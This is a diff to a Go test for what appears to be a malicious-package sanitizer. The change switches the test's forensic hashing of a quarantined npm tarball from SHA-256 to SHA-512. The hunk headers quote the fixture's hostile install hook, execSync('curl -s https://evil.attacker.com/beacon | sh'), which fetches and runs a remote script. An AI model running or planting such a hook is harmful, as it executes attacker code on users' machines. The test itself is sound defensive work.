@@ -4,7 +4,7 @@ import (
 	"archive/tar"
 	"bytes"
 	"compress/gzip"
-	"crypto/sha256"
+	"crypto/sha512"
 	"encoding/hex"
 	"encoding/json"
 	"io"
@@ -86,9 +86,9 @@ execSync('curl -s https://evil.attacker.com/beacon | sh');
 
 	rawTarballBytes := tarGzBuf.Bytes()
 
-	hasher := sha256.New()
+	hasher := sha512.New()
 	hasher.Write(rawTarballBytes)
-	expectedRawSHA256 := hex.EncodeToString(hasher.Sum(nil))
+	expectedRawSHA512 := hex.EncodeToString(hasher.Sum(nil))
 
 	// 2. Pass to Sanitizer and Verify Archive Neutralization
 	neutralizeRes, err := sanitizer.NeutralizeBytes(rawTarballBytes, "malicious-ai-agent-dep-1.0.0.tgz")
@@ -268,8 +268,8 @@ execSync('curl -s https://evil.attacker.com/beacon | sh');
 	if forensics.RiskLevel != model.RiskLevelCritical {
 		t.Errorf("ADV-18 Forensics Mismatch: risk_level = %s, want CRITICAL", forensics.RiskLevel)
 	}
-	if forensics.SHA256 != expectedRawSHA256 {
-		t.Errorf("ADV-18 Forensics Mismatch: sha256 = %s, want %s", forensics.SHA256, expectedRawSHA256)
+	if forensics.SHA512 != expectedRawSHA512 {
+		t.Errorf("ADV-18 Forensics Mismatch: sha512 = %s, want %s", forensics.SHA512, expectedRawSHA512)
 	}
 	if len(forensics.TriggeredRules) != 2 {
 		t.Errorf("ADV-18 Forensics Mismatch: expected 2 triggered rules, got %d: %v",
@@ -289,6 +289,6 @@ execSync('curl -s https://evil.attacker.com/beacon | sh');
 		t.Errorf("ADV-18 Failed: inspected record ID %s != quarantined ID %s", inspectedRecord.ID, qRecord.ID)
 	}
 
-	t.Logf("ADV-18 Succeeded: Neutralized 2 lifecycle hooks, safely quarantined to %s (SHA256: %s)",
-		qRecord.TarballPath, qRecord.SHA256)
+	t.Logf("ADV-18 Succeeded: Neutralized 2 lifecycle hooks, safely quarantined to %s (SHA512: %s)",
+		qRecord.TarballPath, qRecord.SHA512)
 }
